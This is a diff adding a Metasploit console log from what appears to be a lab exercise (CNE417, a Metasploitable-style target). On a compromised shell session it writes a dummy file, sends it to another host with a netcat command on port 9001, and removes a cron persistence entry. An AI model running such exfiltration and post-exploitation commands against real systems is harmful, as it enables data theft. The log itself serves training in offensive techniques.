@@ -1,0 +1,25 @@
+resource (/tmp/p4.rc)> echo === 4.6 exfiltration: dummy file on the target ===
+[*] exec: echo === 4.6 exfiltration: dummy file on the target ===
+
+=== 4.6 exfiltration: dummy file on the target ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt"
+[*] Running 'echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt' on shell session 2 (192.168.175.135)
+CNE417_EXFIL_20261226T114755Z
+003d3eb0dc5d1ee09ad245eeed69000cdf27f3ab780f7bdf7ddb35ff3edb7aec  /tmp/cne417-exfil.txt
+-rw-r--r-- 1 msfadmin msfadmin 30 2026-12-26 06:47 /tmp/cne417-exfil.txt
+
+resource (/tmp/p4.rc)> echo === 4.6 the same file over netcat to 9001 ===
+[*] exec: echo === 4.6 the same file over netcat to 9001 ===
+
+=== 4.6 the same file over netcat to 9001 ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "nc 192.168.175.131 9001 < /tmp/cne417-exfil.txt; echo exfil_rc=$?"
+[*] Running 'nc 192.168.175.131 9001 < /tmp/cne417-exfil.txt; echo exfil_rc=$?' on shell session 2 (192.168.175.135)
+
+resource (/tmp/p4.rc)> sleep 12
+resource (/tmp/p4.rc)> echo === cleanup of the cron entry ===
+[*] exec: echo === cleanup of the cron entry ===
+
+=== cleanup of the cron entry ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "crontab -r; echo cron_removed"
+[*] Running 'crontab -r; echo cron_removed' on shell session 2 (192.168.175.135)
+
